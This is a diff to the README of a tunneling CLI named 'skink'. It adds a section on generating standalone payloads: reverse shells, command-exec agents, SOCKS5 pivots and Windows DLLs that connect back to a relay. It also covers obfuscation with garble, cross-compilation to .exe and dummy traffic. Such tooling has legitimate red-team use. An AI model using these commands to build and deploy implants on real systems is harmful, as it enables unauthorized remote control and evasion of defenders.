@@ -104,6 +104,7 @@ skink tunnel --server relay:9090 --type tcp --local localhost:22  # expose SSH
 skink tunnel --server relay:9090 --type socks5 --socks5-port 1080  # SOCKS5 proxy
 skink exec --server relay:9090 -- ls -la /etc         # remote exec on relay
 skink noise-keygen                           # generate Noise keypair
+skink payload shell --relay relay:9090 --pass SECRET  # reverse shell payload
 ```
 
 ## Features
@@ -781,6 +782,32 @@ bypass_routes:                          # bypass tunnel CIDRs
 skink tunnel --config skink-tunnel.yaml          # load config
 skink tunnel --config skink-tunnel.yaml --watch   # load + hot-reload on changes
 ```
+
+### Payload generation
+
+Generate standalone deployable binaries with baked-in relay configuration.
+No config files or env vars at runtime — everything is compiled into the binary.
+
+```bash
+skink payload shell --relay relay:9090 --pass SECRET          # reverse shell
+skink payload exec  --relay relay:9090 --pass SECRET          # command exec agent
+skink payload socks --relay relay:9090 --pass SECRET          # SOCKS5 pivot
+skink payload dll   --relay relay:9090 --pass SECRET          # Windows DLL
+
+# Cross-compile for any target
+skink payload shell --relay relay:9090 --pass SECRET \
+  --os windows --arch amd64 --outfile payload.exe
+
+# Obfuscate with garble (-literals -tiny -seed=random)
+skink payload shell --relay relay:9090 --pass SECRET --garble
+
+# Custom subdomain and heartbeat
+skink payload shell --relay relay:9090 --pass SECRET \
+  --subdomain myshell --heartbeat 60 --dummy-traffic 30s
+```
+
+The generated binary connects back through the relay on execution.
+Template sources: `cmd/payload-{shell,exec,socks,dll}/`.
 
 ## Privacy & security
 
